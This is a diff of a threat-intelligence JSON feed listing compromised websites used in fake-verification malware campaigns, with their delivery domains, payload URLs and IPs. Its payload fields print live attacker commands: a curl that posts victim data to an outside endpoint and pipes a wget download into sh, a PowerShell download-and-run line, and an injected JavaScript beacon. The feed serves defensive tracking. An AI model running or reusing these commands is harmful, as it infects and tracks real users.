@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "smartcarting.co.uk",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app",
+      "2fsmartcarting.co.uk"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "104.18.18.45"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=9d6ac49c-0e75-46b7-bd0d-7d991ac9c60b&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsmartcarting[.]co[.]uk%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T16%3A11%3A20.708Z&lastShellAt=2026-12-07T16%3A11%3A20.708Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmxdgxio400yr0oml6ji79ugv",
+    "ScannedAt": "2026-12-07T16:12:04.986000+00:00"
+  },
+  {
     "UrlDomain": "app.supportive.lt",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
@@ -8198,41 +8224,5 @@
     ],
     "ReportId": "cmx2230tk01dd0omlixmbjlum",
     "ScannedAt": "2026-11-29T16:30:59.634000+00:00"
-  },
-  {
-    "UrlDomain": "www.islipcountrydeli.com",
-    "DeliveryUrl": [
-      "vendor-application.com",
-      "delivery-js-static.com",
-      "document.head.appendchild"
-    ],
-    "PayloadUrl": [
-      "https://vendor-application.com/MJnBK",
-      "https://delivery-js-static.com"
-    ],
-    "IP": [
-      "45.40.146.94"
-    ],
-    "Related": [
-      {
-        "Value": "https://delivery-js-static.com/e.js?_=1795969036838",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=visit&amp;note=&amp;page=https%3a%2f%2fwww.islipcountrydeli.com%2f&amp;ref=&amp;_=1795969038927",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=click&amp;note=&amp;page=https%3a%2f%2fwww.islipcountrydeli.com%2f&amp;ref=&amp;_=1795969040535",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/MJnBK';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
-    "ResolvedDownloadUrl": [
-      "https://vendor-application.com/MJnBK",
-      "https://delivery-js-static.com"
-    ],
-    "ReportId": "cmx21lsla00v20oml76kn6yk8",
-    "ScannedAt": "2026-11-29T16:17:35.813000+00:00"
   }
 ]
